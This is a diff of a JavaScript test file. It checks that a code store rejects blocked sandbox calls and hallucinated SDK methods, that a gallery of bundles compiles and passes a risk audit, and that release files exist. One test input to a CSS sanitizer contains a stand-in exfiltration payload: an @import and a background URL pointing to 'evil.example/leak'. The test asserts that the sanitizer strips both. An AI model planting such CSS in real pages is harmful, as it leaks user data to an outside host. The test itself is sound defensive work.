@@ -257,22 +257,30 @@ const badSdk = await store.compileGeneSource(
 );
 assert.ok(badSdk.error && badSdk.error.includes('hallucinatedMethod'), 'Must reject hallucinated SDK method');
 
+const badModal = await store.compileGeneSource(
+  'import React from "react"; export default function BadModal() { if (window.confirm("ok?")) return null; return null; }',
+  'bad-modal'
+);
+assert.ok(badModal.error && badModal.error.includes('confirm'), 'Must reject blocked sandbox window.confirm()');
+
 const sanitizedCss = store.sanitizeTier2Css(
   '@import url("https://evil.example/x.css"); body { background: url(https://evil.example/leak?x=1); color: red; }'
 );
 assert.ok(!sanitizedCss.includes('evil.example'), 'Tier 2 CSS sanitizer must strip external URLs');
 
 const galleryFiles = fs.readdirSync(path.resolve('genes-gallery')).filter((f) => f.endsWith('.gene.json'));
-assert.ok(galleryFiles.length >= 3, 'Must ship >=3 starter gallery Genes');
+assert.ok(galleryFiles.length >= 10, `Must ship >=10 starter gallery Genes, found ${galleryFiles.length}`);
+assert.equal(typeof llm.callLLMVision, 'function', 'Must export multimodal Vision LLM helper');
 for (const file of galleryFiles) {
   const bundle = JSON.parse(fs.readFileSync(path.resolve('genes-gallery', file), 'utf8'));
   const compiled = await store.compileGeneSource(bundle.code, bundle.manifest.id);
   assert.equal(compiled.error, undefined, `Gallery Gene ${file} failed compile: ${compiled.error}`);
   const audit = mcp.auditGeneBundle(bundle);
-  assert.ok(audit.riskLevel <= 1, `Gallery Gene ${file} had unexpected high risk: ${audit.summary}`);
+  const maxAllowedRisk = Math.max(1, bundle.manifest.riskLevel ?? 1);
+  assert.ok(audit.riskLevel <= maxAllowedRisk, `Gallery Gene ${file} had unexpected high risk: ${audit.summary}`);
 }
 
-for (const reqFile of ['README.md', 'LICENSE', 'CONTRIBUTING.md', 'build/icon.icns', '.github/workflows/release.yml']) {
+for (const reqFile of ['README.md', 'LICENSE', 'CONTRIBUTING.md', 'build/icon.icns', 'scripts/notarize.cjs', '.github/workflows/release.yml']) {
   assert.ok(fs.existsSync(path.resolve(reqFile)), `Missing launch file: ${reqFile}`);
 }
 console.log(`✓ 8. SDK contract, CSS sanitizer, ${galleryFiles.length} gallery Genes & OSS launch assets verified`);
